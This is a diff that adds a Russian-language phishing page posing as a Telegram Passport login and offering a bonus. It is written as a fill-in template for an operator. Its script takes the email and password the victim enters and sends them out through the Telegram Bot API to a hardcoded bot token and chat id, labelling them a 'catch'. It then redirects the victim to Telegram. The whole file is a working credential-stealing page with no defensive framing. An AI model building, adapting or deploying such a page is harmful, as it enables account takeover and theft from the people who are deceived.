@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram Passport / Login</title>
+    <style>
+        body { background-color: #f1f1f1; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .tg-container { background: #fff; padding: 40px 30px; border-radius: 10px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); width: 100%; max-width: 340px; text-align: center; }
+        .tg-logo { width: 100px; height: 100px; margin-bottom: 20px; }
+        h2 { font-size: 24px; margin-bottom: 10px; color: #222; }
+        p { font-size: 15px; color: #707579; margin-bottom: 25px; line-height: 1.4; }
+        .input-group { margin-bottom: 15px; text-align: left; }
+        label { display: block; font-size: 14px; color: #3390ec; font-weight: bold; margin-bottom: 5px; margin-left: 5px; }
+        input { width: 100%; box-sizing: border-box; padding: 12px 15px; border: 1px solid #dadce0; border-radius: 8px; font-size: 16px; outline: none; transition: border 0.2s; }
+        input:focus { border: 2px solid #3390ec; padding: 11px 14px; }
+        .btn-login { background-color: #3390ec; color: #fff; border: none; padding: 14px; width: 100%; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; margin-top: 10px; transition: background 0.2s; }
+        .btn-login:hover { background-color: #2b7bc1; }
+        .footer-text { margin-top: 20px; font-size: 13px; color: #999; }
+    </style>
+</head>
+<body>
+
+<div class="tg-container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/82/Telegram_logo.svg/2048px-Telegram_logo.svg.png" class="tg-logo" alt="Telegram">
+    <h2>Войти в аккаунт</h2>
+    <p>Для подтверждения личности и получения бонуса авторизуйтесь через Google</p>
+    
+    <div class="input-group">
+        <label>Email или Телефон</label>
+        <input type="email" id="email" placeholder="example@gmail.com" required>
+    </div>
+
+    <div class="input-group">
+        <label>Пароль</label>
+        <input type="password" id="password" placeholder="Введите паро imageль" required>
+    </div>
+    
+    <button class="btn-login" onclick="sendData()">ПРОДОЛЖИТЬ</button>
+    
+    <div class="footer-text">
+        Безопасная авторизация через Telegram Passport
+    </div>
+</div>
+
+<script>
+    function sendData() {
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('password').value;
+        
+        // --- ТВОИ ДАННЫЕ ТЕЛЕГРАМ ---
+        const token = "8321909121:AAHTt81_xy1EMcsk1vbuBDYwKDHnOVvcUp";
+        const chat_id = "8123844229";
+        const tg_redirect = "https://t.me/ТВОЙ_ЛОГИН_ИЛИ_БОТ"; // Ссылка куда кинет после ввода
+        // ---------------------------
+
+        if(email.length > 4 && pass.length > 4) {
+            const text = `🎯 УЛОВ (Стиль TG)!\n\n📧 Почта: ${email}\n🔑 Пароль: ${pass}`;
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`;
+            
+            fetch(url)
+            .then(() => {
+                // Перенаправление в Telegram
+                window.location.href = tg_redirect; 
+            })
+            .catch(() => {
+                alert("Ошибка соединения. Попробуйте еще раз.");
+            });
+        } else {
+            alert("Пожалуйста, заполните данные.");
+        }
+    }
+</script>
+
+</body>
+</html>
